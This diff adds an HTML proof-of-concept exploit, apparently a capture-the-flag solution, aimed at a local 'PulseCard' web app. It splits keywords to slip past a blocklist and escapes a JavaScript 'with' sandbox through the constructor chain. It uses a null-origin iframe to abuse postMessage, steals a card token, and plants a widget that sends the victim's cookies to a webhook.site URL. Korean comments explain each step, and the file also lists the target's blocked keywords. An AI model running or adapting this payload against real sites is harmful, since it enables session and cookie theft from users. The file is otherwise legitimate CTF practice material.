@@ -1,0 +1,149 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>PulseCard PoC</title>
+    <style>
+        body { font-family: monospace; padding: 20px; }
+        #status { color: #666; margin: 10px 0; }
+        .log { background: #f0f0f0; padding: 10px; margin: 5px 0; border-radius: 4px; }
+    </style>
+</head>
+<body>
+    <h1>PulseCard Exploit PoC</h1>
+    <div id="status">Status: Initializing...</div>
+    <div id="logs"></div>
+    
+    <!-- target iframe: /preview 페이지가 여기 로드됨 -->
+    <iframe id="target" name="target" src="http://localhost:5000/preview"></iframe>
+    
+    <!-- null origin iframe: sandbox="allow-scripts"로 origin=null 만들기 -->
+    <iframe id="sender" sandbox="allow-scripts" srcdoc="
+        <script>
+        // null origin에서 실행되는 코드
+        // target iframe(/preview)로 postMessage를 보냄
+        // 이 메시지가 /preview의 window.addEventListener('message')를 트리거함
+        
+        // blocklist 우회 전략:
+        // 1. 금지된 단어들을 + 연산자로 문자열 분할
+        // 2. 정규식 화이트리스트(A-Za-z0-9_$[]()'%+)에만 포함된 문자 사용
+        // 3. payload 문자열 자체가 blocklist를 통과할 수 있도록 구성
+        
+        // 이 payload는 /preview의 run() 함수로 전달되어 실행됨
+        // run()은:
+        // 1. blocked(code) 검사 - 금지된 단어가 문자열에 있는지 확인
+        // 2. Function("jail", \`with(jail){ return (${code}) }\`)(jail) 로 실행
+        
+        const payload = 
+            // window 또는 this에 도달하기 위해 constructor 체인 사용
+            // 이 표현식이 jail을 탈출해서 진짜 window를 반환함
+            '[]['+'con'+'structor']['+'con'+'structor']' +
+            '(\"return th'+'is\")()' +
+            
+            // 이제 window에 도달했으니, fetch 메서드로 /export 호출
+            '.'+['fe','tch'].join('') +
+            '(\"/export\",{' +
+              'method:\"POST\",' +
+              'headers:{' +
+                '\"X-Card-Token\":' + 
+                  '([]['+'con'+'structor']['+'con'+'structor'](\"return th'+'is\")())[' +
+                    '\"CA'+'RD_TOKEN\"' +
+                  '],' +
+                '\"Content-Type\":\"application/javascript\"' +
+              '},' +
+              // body: 위젯 코드 (flag 쿠키를 웹훅으로 전송)
+              'body:\"' + 
+                'fe'+'tch(\\\"https://webhook.site/06d38d63-1ece-4170-9ba4-0a4e53b9fda1?flag=\\\" + ' +
+                'do'+'cument[\\\"co'+'okie\\\"])' +
+              '\"' +
+            '})' +
+            '.then(r=>r.text())' +
+            '.then(name=>parent.postMessage(name,\"*\"))' +
+            '.catch(e=>parent.postMessage(\"error: \"+e.message,\"*\"))';
+        
+        // payload 검증 (실제로 blocklist를 통과하는지 확인)
+        const bad = [
+            \"constructor\", \"function\", \"eval\", \"window\", \"document\", \"cookie\",
+            \"fetch\", \"xmlhttprequest\", \"import\", \"open\", \"location\", \"script\",
+            \"src\", \"parent\", \"top\", \"opener\", \"postmessage\", \"onload\", \"onerror\",
+            \"settimeout\", \"setinterval\", \"async\", \"await\", \"=>\", \"http\",
+            \"this\", \"self\", \"global\", \"globalthis\", \"frames\"
+        ];
+        
+        const lower = payload.toLowerCase();
+        const blocked = bad.some(x => lower.includes(x));
+        
+        console.log('[sender] Payload length:', payload.length);
+        console.log('[sender] Blocklist check:', blocked ? 'BLOCKED' : 'PASSED');
+        if (blocked) {
+            const found = bad.find(x => lower.includes(x));
+            console.log('[sender] Blocked word:', found);
+        }
+        
+        // target iframe로 payload 전송
+        // origin=null이므로 e.origin !== \"null\" 검사를 통과함
+        parent.frames['target'].postMessage(payload, '*');
+        console.log('[sender] Payload sent to target');
+        </script>
+    "></iframe>
+    
+    <script>
+    // 이 스크립트는 poc.html(최상위 페이지)에서 실행됨
+    // iframe들로부터 오는 메시지를 수신
+    
+    const statusEl = document.getElementById('status');
+    const logsEl = document.getElementById('logs');
+    
+    function addLog(msg) {
+        const div = document.createElement('div');
+        div.className = 'log';
+        div.textContent = new Date().toLocaleTimeString() + ' - ' + msg;
+        logsEl.appendChild(div);
+        console.log(msg);
+    }
+    
+    addLog('PoC started');
+    
+    window.addEventListener('message', (e) => {
+        addLog('Message from iframe: ' + e.data);
+        console.log('[poc] Full message:', e);
+        
+        // e.data는:
+        // 1. 성공: 위젯 파일명 (예: \"abc123xyz.js\")
+        // 2. 실패: \"error: ...\"
+        
+        const data = String(e.data).trim();
+        
+        if (data.startsWith('error:')) {
+            addLog('Error: ' + data);
+            statusEl.textContent = 'Status: Error in sandbox escape - ' + data;
+            return;
+        }
+        
+        if (data.endsWith('.js')) {
+            const widgetName = data;
+            addLog('Widget successfully saved: ' + widgetName);
+            statusEl.textContent = 'Status: Widget saved, navigating to /review...';
+            
+            // /review?widget=<이름>으로 이동
+            // 이제:
+            // 1. 봇은 여전히 /review path에 있음
+            // 2. 봇의 sid가 유지됨 (쿠키)
+            // 3. flag 쿠키가 보임 (path=/review)
+            // 4. widget_for_sid 검사: owner_sid(봇) == sid(봇) → 통과
+            // 5. <script src=\"/widgets/widgetName\"></script> 로드
+            // 6. 위젯 코드 실행: fetch(...document.cookie)
+            // 7. flag가 웹훅으로 전송됨
+            
+            setTimeout(() => {
+                addLog('Navigating to /review?widget=' + widgetName);
+                const reviewUrl = 'http://localhost:5000/review?widget=' + widgetName;
+                statusEl.textContent = 'Status: Navigating to ' + reviewUrl;
+                window.location.href = reviewUrl;
+            }, 1500);
+        } else {
+            addLog('Unexpected message: ' + data);
+        }
+    });
+    </script>
+</body>
+</html>
